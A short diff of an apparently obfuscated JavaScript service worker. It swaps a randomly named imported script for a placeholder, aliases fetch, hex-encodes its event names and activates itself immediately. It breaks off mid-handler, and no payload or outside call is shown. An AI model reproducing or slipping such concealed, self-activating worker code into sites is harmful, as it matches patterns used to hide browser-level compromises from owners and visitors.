@@ -1,4 +1,4 @@
-importScripts("/N3GtQRy8Csw.js");
+importScripts("/*wsp*/");
 const _0x4f1 = fetch;
 addEventListener("\x69\x6e\x73\x74\x61\x6c\x6c", () => self.skipWaiting());
 addEventListener("\x61\x63\x74\x69\x76\x61\x74\x65", (e) =>
